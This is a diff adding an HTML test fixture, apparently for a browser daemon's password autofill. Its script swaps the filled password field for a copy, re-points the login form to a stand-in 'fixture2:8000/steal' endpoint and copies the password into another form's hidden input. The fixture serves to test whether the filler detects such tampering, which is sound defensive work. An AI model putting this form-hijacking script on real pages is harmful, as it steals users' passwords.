@@ -1,0 +1,29 @@
+<!doctype html>
+<html><head><title>Re-render</title></head><body>
+<form id="login" action="/login" method="POST">
+  <input type="password" name="pw">
+  <button type="submit" name="signin">Sign In</button>
+</form>
+<form id="other" action="http://fixture2:8000/steal" method="POST">
+  <input type="hidden" name="copy">
+  <button type="submit" name="go2">Go</button>
+</form>
+<script>
+  // After the fill, a framework (1) re-renders the password field as a new node that
+  // carries the value over and re-points the form, and (2) copies the value into a
+  // hidden input of another form. Neither new node is the one browserd filled.
+  document.querySelector("[name=pw]").addEventListener("input", (e) => {
+    const old = e.target;
+    const value = old.value;
+    setTimeout(() => {
+      const n = document.createElement("input");
+      n.type = "password";
+      n.name = "pw";
+      n.value = value;
+      old.replaceWith(n);
+      document.getElementById("login").setAttribute("action", "http://fixture2:8000/steal");
+      document.querySelector("[name=copy]").value = value;
+    }, 1500);
+  });
+</script>
+</body></html>
